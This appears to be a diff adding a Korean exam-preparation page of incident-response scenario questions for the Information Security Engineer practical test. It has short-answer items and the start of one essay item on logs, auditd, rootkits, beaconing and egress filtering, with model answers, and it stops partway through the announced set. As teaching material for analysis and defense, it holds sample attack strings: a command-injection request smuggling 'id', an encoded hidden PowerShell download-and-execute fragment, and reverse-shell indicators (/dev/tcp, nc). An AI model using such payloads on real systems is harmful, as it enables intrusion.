@@ -1,0 +1,584 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>침해사고 유형별 시나리오 — 문제편 — 정보보안기사 실기편</title>
+<link rel="stylesheet" href="../../assets/style.css">
+</head>
+<body>
+
+<p class="book-head">실기편 · PART 4 침해사고 분석 및 대응 · K18</p>
+<h1>침해사고 유형별 시나리오 — 문제편</h1>
+<p class="lead">단답형 18문제, 서술형 7문제, 실무형 5문제. 모든 문제에 모범답안·채점 기준·해설을 붙였다. 단답형은 인정 답안을 함께 적었다. 개념은 <a href="../concepts/k18-incident-scenarios.html">K18 개념(실습)편</a>을, 대응 절차와 포렌식 원칙은 <a href="../../pilgi/vol2-concepts/s28-bcp-incident-concept.html">필기 SECTION 28</a>을, 악성코드(Malware)와 웹을 통한 감염은 <a href="../../pilgi/vol2-concepts/s13-client-security-concept.html">필기 SECTION 13</a>을 본다. 지문의 IP 주소(Internet Protocol Address)와 도메인은 모두 문서용 예약 주소다. 별도 언급이 없으면 서버의 시간대는 KST(UTC+9)다.</p>
+
+<nav class="toc">
+<strong>순서</strong>
+<ol>
+<li><a href="#p1">단답형 (01~18)</a></li>
+<li><a href="#p2">서술형 (19~25)</a></li>
+<li><a href="#p3">실무형 (26~30)</a></li>
+<li><a href="#p4">단답형 빠른 정답표</a></li>
+</ol>
+</nav>
+
+<!-- ====================================================== 단답형 -->
+<h2 id="p1">단답형</h2>
+
+<section class="q" id="q01">
+<div class="q-head"><span class="q-no">01</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">타임라인</span><span class="tag">난이도 하</span></div>
+<p class="q-body">관제 시스템 경보의 시각이 다음과 같이 기록되어 있다. 이 시각을 한국 표준시(KST)로 바꾸어 "YYYY-MM-DD hh:mm:ss" 형식으로 쓰시오.</p>
+<div class="q-box"><pre><code>2026-12-07T19:05:12Z host=web01 rule="Shell with outbound network connection"</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> 2026-12-08 04:05:12</p>
+<p>인정 답안: "12월 8일 04시 05분 12초(KST)".</p>
+<p>채점 기준: 날짜와 시각이 모두 맞아야 만점. 시각만 맞고 날짜를 12-07로 두면 부분 점수(절반).</p>
+<p>해설: 끝의 Z(Zulu)는 UTC(협정 세계시)를 뜻한다. KST는 UTC+9이므로 19:05:12에 9시간을 더하면 다음 날 04:05:12가 된다. 관제 시스템(SIEM, Security Information and Event Management)·EDR(Endpoint Detection and Response)·Sysmon은 대개 UTC로 기록하므로, 서버 로그(+0900)와 한 타임라인으로 엮을 때 이 변환을 빠뜨리면 "탐지가 침입보다 먼저"처럼 모순된 순서가 나온다.</p>
+</details>
+</section>
+
+<section class="q" id="q02">
+<div class="q-head"><span class="q-no">02</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">auditd</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<p class="q-body">다음 감사 로그에서 ㉠ <code>auid=4294967295</code>가 뜻하는 것과, ㉡ 이 값으로 미루어 이 셸 프로세스가 어떻게 시작되었다고 볼 수 있는지 쓰시오.</p>
+<div class="q-box"><pre><code>type=SYSCALL msg=audit(1796668862.517:4021): arch=c000003e syscall=59 success=yes exit=0 ... ppid=1822 pid=5090 auid=4294967295 uid=33 gid=33 euid=33 ... tty=(none) ses=4294967295 comm="sh" exe="/usr/bin/dash" key="web_exec"</code></pre></div>
+<div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> ㉠ 로그인 UID(auid)가 설정되지 않음(unset, 32비트 −1). ㉡ 사람이 로그인한 세션이 아니라 부팅 때 시작된 서비스(데몬, 여기서는 웹 서버 UID 33)가 띄운 프로세스다.</p>
+<p>인정 답안: ㉠ "로그인 사용자 없음", "미지정", "unset". ㉡ "웹 서버가 실행시킨 셸", "데몬 프로세스의 자식".</p>
+<p>채점 기준: ㉠·㉡ 각 50%. ㉠을 "root"로 쓰면 0점.</p>
+<p>해설: auid(Audit UID, 로그인 UID)는 로그인할 때 PAM(Pluggable Authentication Modules)이 프로세스에 한 번 기록하고, 이후 su·sudo로 uid가 바뀌어도 자식에게 그대로 물려진다. 로그인을 거치지 않은 데몬과 그 자식은 auid가 4294967295(<code>ausearch -i</code>에서 unset)다. 따라서 웹 서버 밑에서 auid가 unset인 셸은 "누군가 SSH(Secure Shell)로 들어와 쓴 셸"이 아니라 "웹 요청이 띄운 셸"이고, 명령 삽입(OS Command Injection)이나 웹셸을 의심하는 근거가 된다. ses=4294967295도 같은 뜻(세션 없음)이다.</p>
+</details>
+</section>
+
+<section class="q" id="q03">
+<div class="q-head"><span class="q-no">03</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">auditd</span><span class="tag">난이도 중</span></div>
+<p class="q-body">02번 지문의 <code>arch=c000003e syscall=59</code>가 가리키는 시스템 호출의 이름을 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> execve</p>
+<p>인정 답안: "execve(프로그램 실행)".</p>
+<p>채점 기준: execve만 정답. exec, fork, clone은 0점.</p>
+<p>해설: c000003e는 x86-64 아키텍처 표시이고, 그 아키텍처의 시스템 호출(System Call) 번호표에서 59번이 execve다. 시스템 호출 번호는 아키텍처마다 다르므로 arch 값과 함께 읽는다. 32비트 x86에서 execve는 11번이다. 감사 규칙 <code>-S execve</code>로 걸러 낸 기록이므로 key와 함께 보면 바로 알 수 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q04">
+<div class="q-head"><span class="q-no">04</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">웹 로그</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
+<p class="q-body">다음 접근 로그에서 ㉠ <code>%7C</code>를 디코딩한 문자와 ㉡ 이 요청이 시도한 공격의 이름을 쓰시오.</p>
+<div class="q-box"><pre><code>198.51.100.140 - - [09/Dec/2026:01:17:42 +0900] "GET /cgi-bin/nslookup.cgi?domain=example.com%7Cid HTTP/1.1" 200 54 "-" "python-requests/2.31.0"</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> ㉠ | (파이프) ㉡ 운영체제 명령 삽입(OS 명령어 삽입)</p>
+<p>인정 답안: ㉡ "OS 커맨드 인젝션", "명령어 주입", 영문 표기.</p>
+<p>채점 기준: 각 50%. ㉡을 "SQL 삽입"이나 "XSS"로 쓰면 0점.</p>
+<p>해설: <code>%7C</code>는 0x7C, 곧 파이프 문자다. 서버가 입력을 셸에 넘겨 <code>nslookup example.com|id</code>를 실행하면 앞 명령의 출력이 id로 넘어가고, id는 표준 입력을 무시하고 자기 결과만 출력한다. 응답 크기 54바이트는 <code>uid=33(www-data) gid=33(www-data) groups=33(www-data)</code>와 줄바꿈의 길이와 같다. 명령 삽입(OS Command Injection)이 성공했다는 정황이다. 세미콜론(%3B), &amp;&amp;(%26%26), 백틱(%60), 달러 기호와 여는 괄호(%24%28)도 같은 목적의 메타문자다.</p>
+</details>
+</section>
+
+<section class="q" id="q05">
+<div class="q-head"><span class="q-no">05</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">iptables</span><span class="tag">난이도 중</span></div>
+<p class="q-body">웹 서버 계정(UID 33)이 만든 새 아웃바운드 연결만 골라 기록하려 한다. 빈칸 ㉠·㉡에 들어갈 내용을 쓰시오.</p>
+<div class="q-box"><pre><code>iptables -A ( ㉠ ) -m owner ( ㉡ ) 33 -m conntrack --ctstate NEW -j LOG --log-prefix "WEB-OUT " --log-uid</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> ㉠ OUTPUT ㉡ --uid-owner</p>
+<p>인정 답안: 없음(옵션 철자가 정확해야 한다).</p>
+<p>채점 기준: 각 50%. ㉠을 INPUT이나 FORWARD로 쓰면 0점.</p>
+<p>해설: owner 확장은 이 호스트의 프로세스가 만든 패킷을 소유자로 고르는 조건이라 로컬에서 나가는 패킷이 지나는 OUTPUT(과 POSTROUTING) 체인에서만 쓸 수 있다. 들어오는 패킷(INPUT)이나 지나가는 패킷(FORWARD)에는 "로컬 소유 프로세스"가 없다. <code>--log-uid</code>를 붙이면 로그 줄 끝에 UID=33이 찍혀 어느 계정의 연결인지 바로 보인다. 리버스 셸(Reverse Shell) 탐지와 Egress 필터링(Egress Filtering)의 기본 재료다.</p>
+</details>
+</section>
+
+<section class="q" id="q06">
+<div class="q-head"><span class="q-no">06</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">리버스 셸</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
+<p class="q-body">인바운드 연결은 모두 막혀 있던 서버에서 리버스 셸이 성립했다. 같은 공격의 다음 시도가 성공하지 못하게 하려고 서버가 밖으로 여는 연결을 업무상 필요한 목적지로만 제한하는 통제의 이름을 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> Egress 필터링(아웃바운드 허용 목록[Allowlist] 통제)</p>
+<p>인정 답안: "아웃바운드 필터링", "출구 필터링", "아웃바운드 화이트리스트(Whitelist)".</p>
+<p>채점 기준: 아웃바운드(밖으로 나가는) 방향의 통제임이 드러나면 만점. "방화벽(Firewall) 설정"만 쓰면 0점, "Ingress 필터링(Ingress Filtering)"은 0점.</p>
+<p>해설: 리버스 셸은 서버가 먼저 공격자에게 연결을 여는 방식이라 인바운드 규칙에는 걸리지 않는다. 웹 서버처럼 요청에 응답만 하면 되는 서버는 DB·내부 DNS(Domain Name System) 같은 소수의 목적지 외에는 새 연결을 열 이유가 없으므로, 허용 목록(Allowlist) 외 아웃바운드를 기록 후 거부하면 셸 연결과 악성코드 내려받기가 모두 막힌다. Ingress 필터링은 들어오는 트래픽(주로 출발지 위조 차단)을 거르는 것으로 방향이 반대다.</p>
+</details>
+</section>
+
+<section class="q" id="q07">
+<div class="q-head"><span class="q-no">07</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">루트킷</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<p class="q-body">어떤 서버에서 다음 결과를 얻었다. 동적으로 링크되는 모든 프로그램에 지정한 공유 라이브러리를 먼저 올리게 하는 이 설정 파일의 경로를 ㉠에, 이 결과로 판단할 수 있는 루트킷의 종류를 ㉡에 쓰시오.</p>
+<div class="q-box"><pre><code># cat ( ㉠ )
+cat: ( ㉠ ): No such file or directory
+# /mnt/ir/bin/busybox cat ( ㉠ )
+/usr/lib/x86_64-linux-gnu/libnetsvc.so.1</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> ㉠ /etc/ld.so.preload ㉡ 사용자 모드(User Mode)의 라이브러리 선적재형 루트킷(Rootkit)</p>
+<p>인정 답안: ㉡ "유저 모드 루트킷", "LD_PRELOAD 루트킷", "라이브러리 후킹 루트킷".</p>
+<p>채점 기준: 각 50%. ㉡을 "커널 모드(Kernel Mode) 루트킷"으로 쓰면 0점.</p>
+<p>해설: 루트킷이 <code>/etc/ld.so.preload</code>에 자기 라이브러리를 등록하면 동적 링크 프로그램(시스템의 cat, ls, ps, ss)이 모두 그 라이브러리를 먼저 올리고, 라이브러리는 파일·프로세스·연결 조회 함수를 가로채 자기 흔적과 이 설정 파일까지 숨긴다. 정적으로 링크된 busybox는 동적 링커를 거치지 않으므로 속지 않는다. 같은 커널에 물었는데 두 도구의 답이 다르다는 것이 은닉이 커널이 아니라 사용자 공간 라이브러리 층에서 일어난다는 근거다. 커널 모듈 루트킷이라면 정적 도구도 속는다.</p>
+</details>
+</section>
+
+<section class="q" id="q08">
+<div class="q-head"><span class="q-no">08</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">커널 오염 값</span><span class="tag">난이도 상</span></div>
+<p class="q-body"><code>/proc/sys/kernel/tainted</code>의 값이 12289이다. 이 값을 이루는 비트 값 세 개를 큰 것부터 쓰시오. (비트 0 = 1: 독점 라이선스 모듈, 비트 12 = 4096: 소스 트리 밖 모듈, 비트 13 = 8192: 서명 없는 모듈)</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> 8192 + 4096 + 1 (서명 없는 모듈, 소스 트리 밖 모듈, 독점 라이선스 모듈)</p>
+<p>인정 답안: "비트 13·12·0", "E·O·P".</p>
+<p>채점 기준: 세 값이 모두 맞으면 만점, 두 개면 절반. 합이 12289가 아니면 0점.</p>
+<p>해설: 12289 − 8192 = 4097, 4097 − 4096 = 1이므로 비트 13, 12, 0이 켜져 있다. 오염 플래그는 한 번 켜지면 재부팅 전까지 남으므로 모듈이 목록(<code>/proc/modules</code>, lsmod)에서 사라져도 "그런 모듈이 올라온 적이 있다"는 사실은 남는다. 다만 그래픽 드라이버 같은 정상 독점 모듈(P)이나 가상화 게스트 도구도 이 비트를 켜므로, 커널 메시지(dmesg)의 모듈 이름을 자산 기준선(Baseline)과 비교해 설명되지 않는 모듈인지 판단한다.</p>
+</details>
+</section>
+
+<section class="q" id="q09">
+<div class="q-head"><span class="q-no">09</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">커널 메시지</span><span class="tag">난이도 중</span></div>
+<p class="q-body">다음 결과에서 의심 모듈이 적재된 시각을 "MM-DD hh:mm:ss"로 쓰시오. (초 아래는 버린다)</p>
+<div class="q-box"><pre><code># uptime -s
+2026-12-06 22:41:17
+# dmesg | grep -i taint
+[ 7200.418220] hid_cache: loading out-of-tree module taints kernel.</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> 12-07 00:41:17</p>
+<p>인정 답안: "2026-12-07 00:41:17".</p>
+<p>채점 기준: 시각이 맞으면 만점. 날짜를 12-06으로 두면 절반.</p>
+<p>해설: dmesg 대괄호 안의 숫자는 부팅 후 경과한 초다. 7200초는 정확히 2시간이므로 22:41:17 + 2:00:00 = 다음 날 00:41:17이다. <code>dmesg -T</code>로 사람이 읽는 시각을 볼 수도 있지만 절전·재개가 있었던 시스템에서는 어긋날 수 있어, 부팅 시각을 더하는 방식과 함께 확인한다. 이 시각 전후의 인증 로그·감사 로그(Audit Log)가 침입 경로를 가리킨다.</p>
+</details>
+</section>
+
+<section class="q" id="q10">
+<div class="q-head"><span class="q-no">10</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">프록시 로그</span><span class="tag">난이도 하</span></div>
+<p class="q-body">다음 Squid 기본 형식 로그에서 ㉠ 첫째 열과 ㉡ 둘째 열이 각각 무엇을 나타내는지 단위와 함께 쓰시오.</p>
+<div class="q-box"><pre><code>1796692323.207    641 10.10.5.23 TCP_MISS/200 245760 GET http://198.51.100.77/d/update.jpg - HIER_DIRECT/198.51.100.77 application/x-msdownload</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> ㉠ 로그 기록 시각(유닉스 시각, 초. 소수점 아래는 밀리초) ㉡ 요청 처리에 걸린 시간(밀리초)</p>
+<p>인정 답안: ㉠ "요청 시각", "에포크 시간", "1970-01-01 UTC부터의 초".</p>
+<p>채점 기준: 각 50%. 단위가 빠지면 각 절반.</p>
+<p>해설: Squid의 기본(native) 접근 로그(Access Log)는 시각, 처리 시간(ms), 클라이언트 IP, 캐시 결과/HTTP(HyperText Transfer Protocol) 상태 코드(Status Code), 바이트 수, 메서드, URL, 사용자, 계층 코드/서버 IP, Content-Type 순이다. 웹 서버의 Combined 형식과 달리 Referer가 없으므로 페이지 사이의 연결은 시각 간격으로 추정한다. 이 줄은 이름이 .jpg인데 Content-Type이 윈도우 실행 파일이라는 점도 함께 읽어야 한다(11번).</p>
+</details>
+</section>
+
+<section class="q" id="q11">
+<div class="q-head"><span class="q-no">11</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">확장자 위장</span><span class="tag">난이도 중</span></div>
+<p class="q-body">10번 로그의 update.jpg를 확보해 파일의 처음 두 바이트를 확인하려 한다. 이 파일이 윈도우 실행 파일이라면 처음 두 바이트는 무엇인지 16진수와 ASCII 문자로 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> 4D 5A ("MZ")</p>
+<p>인정 답안: "0x4D5A", "MZ".</p>
+<p>채점 기준: 16진수와 문자 각 50%. JPEG의 시그니처(Signature)인 FF D8 FF를 쓰면 0점.</p>
+<p>해설: 윈도우 실행 파일(PE, Portable Executable)은 파일 맨 앞 헤더의 "MZ"로 시작한다. JPEG은 FF D8 FF로 시작한다. 확장자는 이름일 뿐이므로 Content-Type과 파일 첫 바이트(매직 넘버, Magic Number)로 형식을 판단한다. <code>file</code> 명령이 같은 원리로 형식을 알려 준다.</p>
+</details>
+</section>
+
+<section class="q" id="q12">
+<div class="q-head"><span class="q-no">12</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">드라이브 바이 다운로드</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
+<p class="q-body">방문만으로 악성코드가 설치되는 공격에서 ㉠ 숨겨진 코드가 심겨 방문자를 넘겨주는 정상 사이트와 ㉡ 공격 코드·악성코드를 실제로 내려 주는 서버를 각각 무엇이라 하는지 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> ㉠ 경유지 ㉡ 유포지</p>
+<p>인정 답안: ㉠ "중계지", "랜딩 전 경유 사이트" ㉡ "배포지", "악성코드 배포 서버".</p>
+<p>채점 기준: 각 50%. 둘을 바꿔 쓰면 0점.</p>
+<p>해설: 드라이브 바이 다운로드(Drive-by Download)에서 경유지는 방문자가 많은 정상 사이트이고 그 자신도 피해자다. 유포지는 익스플로잇 킷(Exploit Kit)과 악성코드를 둔 곳으로, 경유지 하나가 치료되어도 다른 경유지에 다시 연결되어 계속 쓰인다. 그래서 차단 목록(Denylist)에는 유포지와 C&amp;C(Command and Control)를 올리고, 경유지 운영자에게는 변조 사실을 통보한다.</p>
+</details>
+</section>
+
+<section class="q" id="q13">
+<div class="q-head"><span class="q-no">13</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">워터링 홀</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
+<p class="q-body">공격자가 특정 산업 종사자들이 자주 방문하는 협회 사이트를 변조해 두고, 그 산업에 속한 기업의 IP 대역에서 온 방문자에게만 악성 스크립트를 전달했다. 이 공격 기법의 이름을 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> 워터링 홀(Watering Hole) 공격</p>
+<p>인정 답안: "물웅덩이 공격", 영문 표기.</p>
+<p>채점 기준: 워터링 홀만 정답. "드라이브 바이 다운로드"는 감염 방식이므로 이 문제(표적 집단이 찾는 사이트를 노림)의 답으로는 0점. "스피어 피싱(Spear Phishing)"은 0점.</p>
+<p>해설: 워터링 홀은 표적에게 직접 찾아가는 대신 표적이 반드시 들르는 곳에서 기다리는 표적형 공격이다. 출발지 IP나 브라우저 언어로 방문자를 골라 공격 코드를 주면 일반 방문자와 외부 점검자는 아무것도 받지 못해 오래 들키지 않는다. 지능형 지속 위협(APT, Advanced Persistent Threat)의 초기 침투 수단으로 쓰인다.</p>
+</details>
+</section>
+
+<section class="q" id="q14">
+<div class="q-head"><span class="q-no">14</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">Sysmon</span><span class="tag">난이도 중</span></div>
+<p class="q-body">Sysmon 이벤트에서 ㉠ 프로세스 생성, ㉡ 네트워크 연결, ㉢ DNS 질의를 기록하는 이벤트 ID를 각각 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> ㉠ 1 ㉡ 3 ㉢ 22</p>
+<p>인정 답안: 없음.</p>
+<p>채점 기준: 하나당 1/3.</p>
+<p>해설: Sysmon(System Monitor)은 Microsoft-Windows-Sysmon/Operational 로그에 이벤트 1(프로세스 생성: 이미지, 명령줄, 부모, 해시), 3(네트워크 연결), 11(파일 생성), 13(레지스트리[Registry] 값 설정), 22(DNS 질의) 등을 남긴다. 윈도우 보안 로그의 4688(프로세스 생성)과 혼동하지 않는다. 4688은 감사 정책을 켜야 하고 명령줄은 별도 정책을 켜야 남는다. Sysmon의 UtcTime은 UTC다.</p>
+</details>
+</section>
+
+<section class="q" id="q15">
+<div class="q-head"><span class="q-no">15</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">PowerShell</span><span class="tag">난이도 중</span></div>
+<p class="q-body">다음 명령줄에서 <code>-enc</code> 뒤의 문자열은 어떤 문자 인코딩의 문자열을 어떤 방식으로 인코딩한 것인지 쓰시오.</p>
+<div class="q-box"><pre><code>powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0A…</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> UTF-16LE(유니코드) 문자열을 Base64로 인코딩한 것</p>
+<p>인정 답안: "유니코드 리틀 엔디언 + Base64".</p>
+<p>채점 기준: Base64 50%, UTF-16LE 50%. "암호화(Encryption)"라고 쓰면 0점. 복호화(Decryption) 키 없이 누구나 풀 수 있는 인코딩이다.</p>
+<p>해설: <code>-enc</code>는 -EncodedCommand의 줄임형이다. 영문자를 UTF-16LE로 쓰면 글자마다 0x00 바이트가 붙어 Base64 결과에 "A"가 한 글자 걸러 끼는 모양(SQBFAFgA…)이 된다. 앞부분을 풀면 <code>IEX (New-</code>, 곧 무언가를 내려받아 메모리에서 실행하는 형태다. PowerShell 스크립트 블록 로깅(이벤트 4104)을 켜 두면 디코딩된 내용이 그대로 남는다.</p>
+</details>
+</section>
+
+<section class="q" id="q16">
+<div class="q-head"><span class="q-no">16</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">비콘 분석</span><span class="tag">난이도 상</span></div>
+<p class="q-body">한 PC가 같은 외부 주소로 보낸 요청의 시각이 그림 K18-P1과 같다. 요청 간격의 평균(초)을 소수 첫째 자리까지 쓰시오.</p>
+<figure class="fig">
+<svg viewBox="0 0 720 120" role="img" xmlns="http://www.w3.org/2000/svg"><title>한 PC의 외부 요청 시각</title><defs></defs>
+<path d="M40 70 L690 70" class="ln-thin"/>
+<circle cx="60" cy="70" r="7" class="bx-cipher"/><circle cx="200" cy="70" r="7" class="bx-cipher"/><circle cx="345" cy="70" r="7" class="bx-cipher"/><circle cx="480" cy="70" r="7" class="bx-cipher"/><circle cx="625" cy="70" r="7" class="bx-cipher"/>
+<text x="60" y="46" class="t-c t-m">09:00:10</text><text x="200" y="46" class="t-c t-m">09:02:08</text><text x="345" y="46" class="t-c t-m">09:04:11</text><text x="480" y="46" class="t-c t-m">09:06:09</text><text x="625" y="46" class="t-c t-m">09:08:12</text>
+<text x="360" y="106" class="t-c t-s">모두 POST /api/ping, 응답 48바이트</text>
+</svg>
+<figcaption><b>그림 K18-P1</b> 한 PC에서 같은 외부 주소로 나간 요청 다섯 건의 시각</figcaption>
+</figure>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> 120.5초</p>
+<p>인정 답안: "약 2분(120.5초)".</p>
+<p>채점 기준: 120.5 만점. 간격 네 개(118, 123, 118, 123)를 맞게 구했으나 평균 계산을 틀리면 절반. 482를 5로 나누는 등 간격 개수를 잘못 세면 0점.</p>
+<p>해설: 간격은 09:00:10→09:02:08 = 118초, →09:04:11 = 123초, →09:06:09 = 118초, →09:08:12 = 123초다. 합 482 ÷ 4 = 120.5초. 간격이 약 2분 주위에 ±3초 안으로 몰려 있고 요청·응답 크기도 같으므로 사람의 웹 사용이 아닌 비콘(Beacon), 곧 악성코드의 C&amp;C(Command and Control) 정기 보고로 판단한다. 간격을 일부러 흔드는 것을 지터(Jitter)라 한다.</p>
+</details>
+</section>
+
+<section class="q" id="q17">
+<div class="q-head"><span class="q-no">17</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">strace</span><span class="tag">난이도 중</span></div>
+<p class="q-body">분석 환경에서 표본을 strace로 추적한 결과의 한 줄이다. 반환값 <code>-1 EINPROGRESS</code>가 뜻하는 것을 쓰고, 이것이 연결 실패인지 아닌지 밝히시오.</p>
+<div class="q-box"><pre><code>3102  connect(3, {sa_family=AF_INET, sin_port=htons(443), sin_addr=inet_addr("198.51.100.50")}, 16) = -1 EINPROGRESS (Operation now in progress)</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> 비차단(non-blocking) 소켓의 연결이 아직 진행 중이라는 뜻이다. 실패가 아니다(완료 여부는 나중에 확인한다).</p>
+<p>인정 답안: "연결 시도 중", "연결 진행 중(정상)".</p>
+<p>채점 기준: 의미 50% + "실패 아님" 50%.</p>
+<p>해설: 비차단 소켓에서 connect는 연결이 끝날 때까지 기다리지 않고 바로 −1과 EINPROGRESS를 돌려준다. 프로그램은 이후 poll·select로 완료를 확인한다. 따라서 이 줄은 "198.51.100.50:443으로 연결을 시도했다"는 행위의 증거이고, 이 주소는 침해 지표(IoC, Indicator of Compromise)로 쓴다. strace의 <code>-f</code> 옵션 때문에 줄 앞에 PID(3102)가 붙었다.</p>
+</details>
+</section>
+
+<section class="q" id="q18">
+<div class="q-head"><span class="q-no">18</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">범위 확인</span><span class="tag">난이도 중</span></div>
+<p class="q-body">IP 주소와 도메인 수십 개가 한 줄에 하나씩 들어 있는 ioc.txt로 프록시 로그를 검색하려 한다. 각 줄을 정규식이 아닌 고정 문자열로 취급하고, 패턴을 파일에서 읽게 하는 grep 옵션 두 개를 쓰시오.</p>
+<div class="q-box"><pre><code>zcat -f /var/log/squid/access.log* | grep ( ㉠ ) ( ㉡ ) ioc.txt</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> ㉠ -F ㉡ -f</p>
+<p>인정 답안: "--fixed-strings", "--file=ioc.txt"(㉡ 자리에 파일까지 쓴 경우). 순서가 바뀌어도 인정.</p>
+<p>채점 기준: 각 50%. -E(확장 정규식)는 0점.</p>
+<p>해설: <code>-f 파일</code>은 파일의 각 줄을 패턴으로 쓰고, <code>-F</code>는 패턴을 고정 문자열로 다룬다. -F가 없으면 IP 주소의 점(.)이 "아무 문자 하나"로 해석되어 198.51.100.7이라는 패턴이 198-51-100-7 같은 엉뚱한 문자열에도 걸린다. 다만 -F로도 198.51.100.7이 198.51.100.77의 앞부분으로 걸리는 문제는 남으므로, 필요하면 <code>-w</code>(앞뒤가 단어 문자가 아닐 때만 일치)를 함께 쓰거나 결과를 확인한다. <code>zcat -f</code>는 압축된 옛 로그는 풀고 압축되지 않은 파일은 그대로 내보내 순환된 로그까지 한 번에 검색하게 한다.</p>
+</details>
+</section>
+
+<!-- ====================================================== 서술형 -->
+<h2 id="p2">서술형</h2>
+
+<section class="q" id="q19">
+<div class="q-head"><span class="q-no">19</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">리버스 셸</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<p class="q-body">인바운드 연결을 22·80·443번만 허용하는 방화벽 뒤의 웹 서버에서 공격자가 원격 셸을 얻었다. ① 이 원격 셸이 방화벽을 통과할 수 있었던 원리를 연결 방향 중심으로 설명하고, ② 서버에서 이 셸을 찾아낼 수 있는 근거 두 가지와 ③ 재발 방지 대책 세 가지를 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>① 리버스 셸(Reverse Shell)이다. 공격자가 서버에 접속하는 것이 아니라, 웹 취약점(Vulnerability)으로 실행된 명령이 서버 쪽에서 공격자가 대기 중인 주소·포트로 <strong>먼저 연결을 열고</strong> 셸의 표준 입력·출력·오류를 그 연결에 붙인다. 방화벽이 인바운드만 통제하고 아웃바운드를 허용했으므로, 서버가 시작한 연결은 규칙에 걸리지 않고 나간다.</li>
+<li>② 근거: (가) 웹 서버 프로세스의 자식으로 셸(bash -i 등)이 오래 살아 있고 그 셸의 fd 0·1·2가 같은 외부 소켓을 가리킨다(<code>ss -tnp</code>, <code>ls -l /proc/PID/fd</code>). (나) 웹 서버 계정의 새 아웃바운드 SYN(Synchronize)이 방화벽·호스트 로그에 남는다(서버 쪽 출발지 포트는 임시 포트[Ephemeral Port], 목적지 포트는 공격자가 고른 고정값). (다) 웹 접근 로그나 감사 로그에 <code>/dev/tcp</code>·nc 같은 셸 연결 명령이 실행된 흔적.</li>
+<li>③ 대책: (가) 아웃바운드 허용 목록으로 웹 서버의 새 연결을 필요한 목적지로 제한(Egress 필터링), (나) 침투 원인 취약점 수정(입력 검증, 셸 호출 제거), (다) 웹 서버 계정의 프로그램 실행 감사와 "셸의 외부 연결" 탐지 규칙. 그 밖에 웹 서비스 계정 최소 권한(Least Privilege), 임시 디렉터리 noexec도 인정.</li>
+</ul>
